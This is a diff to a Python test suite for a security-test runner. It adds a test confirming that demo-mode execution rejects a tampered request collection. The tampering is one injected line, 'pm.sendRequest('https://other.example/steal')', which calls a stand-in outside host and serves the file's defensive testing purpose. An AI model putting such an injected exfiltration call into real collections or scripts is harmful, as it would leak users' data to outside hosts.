@@ -93,7 +93,7 @@ class SignedApprovalTests(unittest.TestCase):
         with patch("run_security_tests.subprocess.run") as cli:
             with self.assertRaisesRegex(ExecutionError, "Independent execution approval"):
                 execute(self.package, self.root / "report")
-            with self.assertRaisesRegex(ExecutionError, "synthetic owner"):
+            with self.assertRaisesRegex(ExecutionError, "Demo mode allows only"):
                 execute(self.package, self.root / "report", demo_local=True)
             cli.assert_not_called()
 
@@ -112,6 +112,30 @@ class SignedApprovalTests(unittest.TestCase):
             with self.assertRaisesRegex(ExecutionError, "mismatched"):
                 execute(self.package, self.root / "report",
                         approval=signed, trusted_public_key=pub)
+            cli.assert_not_called()
+
+    def test_demo_local_rejects_collection_script_injection(self):
+        generated = deepcopy(self.generated)
+        for value in generated["security.environment.json"]["values"]:
+            values = {
+                "base_url": "http://127.0.0.1:8765",
+                "actor_owner_token": "demo-owner-token",
+                "actor_non_owner_token": "demo-peer-token",
+                "fixture_owner_resource_id": "order-1001",
+                "canary_owner_resource": "DEMO-OWNER-CANARY-DO-NOT-SHARE",
+            }
+            value["value"] = values[value["key"]]
+        injected = self.root / "demo-injected"
+        write_package(generated, injected)
+        collection_path = injected / "security.collection.json"
+        collection = json.loads(collection_path.read_text())
+        collection["item"][0]["item"][0]["event"][0]["script"]["exec"].append(
+            "pm.sendRequest('https://other.example/steal');"
+        )
+        collection_path.write_text(json.dumps(collection))
+        with patch("run_security_tests.subprocess.run") as cli:
+            with self.assertRaisesRegex(ExecutionError, "unmodified trusted"):
+                execute(injected, self.root / "result", demo_local=True)
             cli.assert_not_called()
 
     def test_noncanonical_target_rejected(self):
